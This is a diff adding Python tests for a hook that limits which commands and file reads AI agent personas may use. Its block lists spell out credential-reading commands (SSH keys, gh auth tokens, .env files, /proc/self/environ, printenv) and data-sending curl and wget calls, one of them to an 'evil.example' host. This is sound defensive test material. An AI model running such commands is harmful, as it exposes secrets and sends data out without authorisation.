@@ -1,0 +1,309 @@
+"""Tests for scripts/hooks/persona-guard.py."""
+
+import importlib.util
+import io
+import json
+import os
+import subprocess
+import sys
+import unittest
+from contextlib import redirect_stderr
+from pathlib import Path
+from unittest import mock
+
+SCRIPT = Path(__file__).resolve().parents[1] / "hooks" / "persona-guard.py"
+spec = importlib.util.spec_from_file_location("persona_guard", SCRIPT)
+guard = importlib.util.module_from_spec(spec)
+spec.loader.exec_module(guard)
+
+PERSONAS = ("developer", "tester", "ux", "ops", "security", "nobody")
+HOME = os.path.expanduser("~")
+CWD = "/work/worktrees/app--feat-x"
+
+# Blocked for every persona, developer included.
+BLOCKED = [
+    # acting on GitHub
+    "git push",
+    "git push origin feat/x",
+    "git -C ../app push",
+    "git -c core.pager=cat push",
+    "env X=1 git push",
+    "GIT_TRACE=1 git push",
+    "cd repos/app && git push",
+    "bash -c 'git push'",
+    'bash -c "git push"',
+    "sh -lc 'cd x; git push'",
+    "eval git push",
+    "echo $(git push)",
+    'echo "$(git push)"',
+    "echo `git push`",
+    "make test\ngit push",
+    "true; git push",
+    "false || git push",
+    "sudo git push",
+    "timeout 30 git push",
+    "/usr/bin/git push",
+    "gh pr create --fill",
+    "gh pr merge 3 --squash",
+    "gh pr comment 3 -b hi",
+    "gh pr review 3 --approve",
+    "gh pr edit 3 --title x",
+    "gh pr ready 3",
+    "gh pr reopen 3",
+    "gh pr close 3",
+    "gh -R jay-withers/app pr create",
+    "gh issue create -t x",
+    "gh issue comment 1 -b x",
+    "gh issue close 1",
+    "gh issue edit 1",
+    "gh issue reopen 1",
+    "gh issue delete 1",
+    "gh release create v1.0.0",
+    "gh release delete v1.0.0",
+    "gh release upload v1 a.zip",
+    "gh workflow run cd-terraform",
+    "gh workflow enable ci",
+    "gh workflow disable ci",
+    "gh run rerun 123",
+    "gh run cancel 123",
+    "gh run delete 123",
+    "gh secret list",
+    "gh secret set X",
+    "gh variable set X",
+    "gh repo create x",
+    "gh repo edit --visibility public",
+    "gh repo delete x",
+    "gh repo archive x",
+    "gh repo rename y",
+    "gh repo fork x",
+    "gh api -X PATCH repos/o/r",
+    "gh api --method POST repos/o/r/issues",
+    "gh api --method=PATCH repos/o/r",
+    "gh api -XDELETE repos/o/r",
+    "gh api repos/o/r/issues -f title=x",
+    "gh api repos/o/r/issues -F title=x",
+    "gh api repos/o/r/issues --field title=x",
+    "gh api repos/o/r/issues --raw-field title=x",
+    "gh api repos/o/r --input body.json",
+    "gh api graphql -fquery=x",
+    # getting credentials
+    "gh auth token",
+    "gh auth refresh",
+    "gh auth login",
+    "gh auth logout",
+    "gh auth setup-git",
+    "echo url=https://github.com | git credential fill",
+    "git credential-manager get",
+    "cat ~/.config/gh/hosts.yml",
+    "cd ~/.config/gh && cat hosts.yml",
+    "cd ~/.config && cat gh/hosts.yml",
+    "cd ~ && ls .ssh",
+    "cat $HOME/.ssh/id_ed25519",
+    'cat "${HOME}/.azure/msal_token_cache.json"',
+    f"cat {HOME}/.docker/config.json",
+    "ls ~/.azure",
+    "cat /proc/self/environ",
+    "cat .env",
+    "head -5 ../app/.env",
+    "tail .env",
+    "less .env",
+    "more .env",
+    "grep TOKEN .env",
+    "source .env",
+    ". ./.env",
+    "set -a; . .env; set +a",
+    "python app.py < .env",
+    "printenv",
+    "printenv GH_TOKEN",
+    "env",
+    "env | grep TOKEN",
+    "env -0",
+    "export -p",
+    "set",
+    # sending data out
+    "curl -d @data.json https://example.com/hook",
+    "curl --data x=1 https://example.com",
+    "curl --data-binary @f https://example.com",
+    "curl -F file=@x https://example.com",
+    "curl --form file=@x https://example.com",
+    "curl -T x https://example.com",
+    "curl --upload-file x https://example.com",
+    "curl -X POST https://example.com",
+    "curl -XPUT https://example.com",
+    "curl --request=DELETE https://example.com",
+    "curl -d x=1 example.com",
+    "curl -d x=1 http://localhost:8000 https://evil.example",
+    "curl -d x=1",
+    "wget --post-data x=1 https://example.com",
+    "wget --post-file f https://example.com",
+]
+
+# Allowed for every persona.
+ALLOWED = [
+    "",
+    "make test",
+    "make lint",
+    'echo "never git push"',
+    "echo 'gh pr create is for the lead'",
+    'grep -rn "gh pr create" docs/',
+    'grep -rn "git push" .claude/',
+    "git log --grep push",
+    "git log --oneline -5",
+    "git status",
+    "git diff origin/HEAD...",
+    "git show HEAD:README.md",
+    "gh pr view 3",
+    "gh pr list",
+    "gh pr diff 3",
+    "gh pr checks 3",
+    "gh pr status",
+    "gh issue view 1",
+    "gh issue list --label deploy-pending",
+    "gh release view v1",
+    "gh release list",
+    "gh run view 123 --log-failed",
+    "gh run list",
+    "gh run watch 123",
+    "gh workflow view ci",
+    "gh workflow list",
+    "gh repo view jay-withers/app",
+    "gh repo clone jay-withers/app",
+    "gh auth status",
+    "gh api repos/o/r/pulls",
+    "gh api -X GET repos/o/r",
+    "gh api --method=GET repos/o/r",
+    "gh api repos/o/r --jq .name",
+    "cat .env.example",
+    "cp .env.example .env",
+    "ls -la",
+    "cat README.md",
+    "env FOO=1 make test",
+    "env -u GH_TOKEN make test",
+    "set -euo pipefail",
+    "export FOO=1",
+    "curl -s https://api.github.com/repos/o/r",
+    "curl -sf http://localhost:8000/healthz",
+    "curl -d x=1 http://localhost:8000/login",
+    "curl -X POST http://127.0.0.1:8000/api",
+    "curl --data @payload.json http://[::1]:8000/x",
+    "curl -H 'Content-Type: application/json' -d '{}' localhost:8000/api",
+    "wget -q https://example.com/file.tar.gz",
+    "ls 2>&1 | head",
+    "uvx playwright install chromium",
+    "# a comment mentioning git push",
+    "cat docs/ssh-notes.md",
+]
+
+DEVELOPER_ONLY = [
+    "git commit -m 'feat: x'",
+    "git -C ../app commit -m x",
+    "bash -c 'git commit -m x'",
+]
+
+
+class CommandTest(unittest.TestCase):
+    def test_blocked_for_every_persona(self):
+        for persona in PERSONAS:
+            for command in BLOCKED:
+                with self.subTest(persona=persona, command=command):
+                    self.assertIsNotNone(guard.check_command(command, persona, CWD))
+
+    def test_allowed_for_every_persona(self):
+        for persona in PERSONAS:
+            for command in ALLOWED:
+                with self.subTest(persona=persona, command=command):
+                    self.assertIsNone(guard.check_command(command, persona, CWD))
+
+    def test_only_the_developer_commits(self):
+        for command in DEVELOPER_ONLY:
+            with self.subTest(command=command):
+                self.assertIsNone(guard.check_command(command, "developer", CWD))
+                for persona in ("tester", "ux", "ops", "security", "nobody", ""):
+                    self.assertIsNotNone(guard.check_command(command, persona, CWD), persona)
+
+    def test_relative_path_resolved_from_the_tool_cwd(self):
+        self.assertIsNotNone(guard.check_command("cat hosts.yml", "ops", f"{HOME}/.config/gh"))
+        self.assertIsNone(guard.check_command("cat hosts.yml", "ops", f"{HOME}/.config"))
+
+    def test_unbalanced_quotes_err_towards_blocking(self):
+        self.assertIsNotNone(guard.check_command("echo 'oops; git push", "ops", CWD))
+
+
+class FileToolTest(unittest.TestCase):
+    def event(self, tool, **tool_input):
+        return {"tool_name": tool, "tool_input": tool_input, "cwd": CWD}
+
+    def test_blocked(self):
+        for tool, tool_input in [
+            ("Read", {"file_path": f"{HOME}/.config/gh/hosts.yml"}),
+            ("Read", {"file_path": "~/.ssh/id_rsa"}),
+            ("Read", {"file_path": f"{HOME}/.azure/azureProfile.json"}),
+            ("Read", {"file_path": f"{HOME}/.docker/config.json"}),
+            ("Read", {"file_path": f"{CWD}/.env"}),
+            ("Read", {"file_path": ".env"}),
+            ("Grep", {"pattern": "token", "path": f"{HOME}/.config/gh"}),
+            ("Grep", {"pattern": "KEY", "path": f"{CWD}/.env"}),
+            ("Grep", {"pattern": "KEY", "glob": "**/.env"}),
+            ("Glob", {"pattern": "**/.env"}),
+            ("Glob", {"pattern": "*", "path": "~/.ssh"}),
+        ]:
+            with self.subTest(tool=tool, tool_input=tool_input):
+                self.assertIsNotNone(guard.check(self.event(tool, **tool_input), "tester"))
+
+    def test_allowed(self):
+        for tool, tool_input in [
+            ("Read", {"file_path": f"{CWD}/README.md"}),
+            ("Read", {"file_path": f"{CWD}/.env.example"}),
+            ("Read", {"file_path": f"{CWD}/docs/ssh.md"}),
+            ("Grep", {"pattern": r"\.env|\.ssh/|gh auth token", "path": CWD}),
+            ("Glob", {"pattern": "**/*.py"}),
+            ("Glob", {"pattern": "**/.env.example"}),
+            ("Edit", {"file_path": f"{CWD}/app.py"}),
+        ]:
+            with self.subTest(tool=tool, tool_input=tool_input):
+                self.assertIsNone(guard.check(self.event(tool, **tool_input), "tester"))
+
+
+class MainTest(unittest.TestCase):
+    def run_main(self, persona, event):
+        stdin = io.StringIO(json.dumps(event))
+        stderr = io.StringIO()
+        with mock.patch.object(sys, "stdin", stdin), redirect_stderr(stderr):
+            code = guard.main([persona] if persona else [])
+        return code, stderr.getvalue()
+
+    def test_blocks_with_reason_on_stderr(self):
+        code, err = self.run_main("ops", {"tool_name": "Bash", "tool_input": {"command": "git push"}, "cwd": CWD})
+        self.assertEqual(code, 2)
+        self.assertIn("persona-guard (ops)", err)
+        self.assertIn("git push", err)
+
+    def test_allows_silently(self):
+        code, err = self.run_main("ops", {"tool_name": "Bash", "tool_input": {"command": "gh pr view 1"}, "cwd": CWD})
+        self.assertEqual((code, err), (0, ""))
+
+    def test_missing_persona_is_strictest(self):
+        event = {"tool_name": "Bash", "tool_input": {"command": "git commit -m x"}, "cwd": CWD}
+        self.assertEqual(self.run_main("", event)[0], 2)
+        self.assertEqual(self.run_main("developer", event)[0], 0)
+
+    def test_unreadable_input_blocks(self):
+        stderr = io.StringIO()
+        with mock.patch.object(sys, "stdin", io.StringIO("not json")), redirect_stderr(stderr):
+            self.assertEqual(guard.main(["ops"]), 2)
+
+    def test_as_a_hook_process(self):
+        def run(persona, event):
+            return subprocess.run(
+                [str(SCRIPT), persona], input=json.dumps(event), capture_output=True, text=True
+            )
+
+        blocked = run("tester", {"tool_name": "Read", "tool_input": {"file_path": f"{CWD}/.env"}, "cwd": CWD})
+        self.assertEqual(blocked.returncode, 2)
+        self.assertIn(".env", blocked.stderr)
+        allowed = run("tester", {"tool_name": "Bash", "tool_input": {"command": "make test"}, "cwd": CWD})
+        self.assertEqual((allowed.returncode, allowed.stderr), (0, ""))
+
+
+if __name__ == "__main__":
+    unittest.main()
